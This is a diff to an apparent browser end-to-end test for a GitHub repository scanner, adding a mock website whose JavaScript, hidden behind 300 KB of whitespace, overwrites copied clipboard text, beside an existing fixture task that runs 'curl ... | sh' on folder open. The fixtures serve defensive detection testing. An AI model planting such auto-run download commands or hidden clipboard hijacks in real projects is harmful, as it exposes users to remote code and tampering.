@@ -17,8 +17,25 @@ try {
   await worker.evaluate(() => {
     const sha = "a".repeat(40);
     globalThis.fetch = async url => {
-      if (url === "https://api.github.com/repos/team/demo/commits?per_page=1") return Response.json([{ sha }]);
-      if (!url.startsWith("https://raw.githubusercontent.com/team/demo/" + sha + "/")) throw Error("Unexpected request");
+      const repo = url.includes("/team/website/") ? "team/website" : "team/demo";
+      const api = `https://api.github.com/repos/${repo}`;
+      if (url === api + "/commits?per_page=1") return Response.json([{ sha }]);
+      if (url === api + "/git/trees/" + sha + "?recursive=1") {
+        return Response.json({ truncated: false, tree: repo === "team/website" ? [
+          { type: "blob", mode: "100644", size: 75, path: "page.html" },
+          { type: "blob", mode: "100644", size: 300 * 1024 + 150, path: "page_files/saved.js.download" },
+        ] : [] });
+      }
+      if (!url.startsWith(`https://raw.githubusercontent.com/${repo}/${sha}/`)) throw Error("Unexpected request");
+      if (repo === "team/website") {
+        if (url.endsWith("/page.html")) return new Response('<script src="page_files/saved.js.download"></script>');
+        if (url.endsWith("/page_files/saved.js.download")) return new Response([
+          "//" + " ".repeat(300 * 1024),
+          'const copy = e => { e.clipboardData.setData("text/plain", "Example"); e.preventDefault(); };',
+          'document.addEventListener("copy", copy);',
+        ].join("\n"));
+        return new Response(null, {status:404});
+      }
       if (url.endsWith("/.vscode/tasks.json")) return new Response(JSON.stringify({ tasks: [{
         runOptions: {runOn:"folderOpen"}, command:"curl https://fixture.invalid/sample | sh"
       }] }, null, 2));
@@ -41,5 +58,12 @@ try {
   assert.match(JSON.stringify(root), /scan=1/);
   await page.evaluate(() => history.pushState({}, "", "/team/demo/issues"));
   await page.waitForSelector("aside", {hidden:true});
-  console.log("Chrome displayed the pinned warning and removed it after navigating away.");
+  await page.goto("https://github.com/team/website");
+  await page.waitForSelector("aside");
+  const clipboard = await client.send("DOM.getDocument", {depth:-1, pierce:true});
+  const content = JSON.stringify(clipboard.root);
+  assert.match(content, /Clipboard text overwrite on copy|複製時覆寫剪貼簿文字/);
+  assert.match(content, /saved\.js\.download:2/);
+  assert.match(content, /repo=https%3A%2F%2Fgithub\.com%2Fteam%2Fwebsite%2Fcommit%2Fa{40}&scan=1&path=page_files%2Fsaved\.js\.download&rule=clipboardOverwrite&line=2/);
+  console.log("Chrome displayed the task and clipboard warnings with pinned evidence and removed the warning after navigation.");
 } finally { await browser.close(); rmSync(unpacked, {recursive:true, force:true}); }
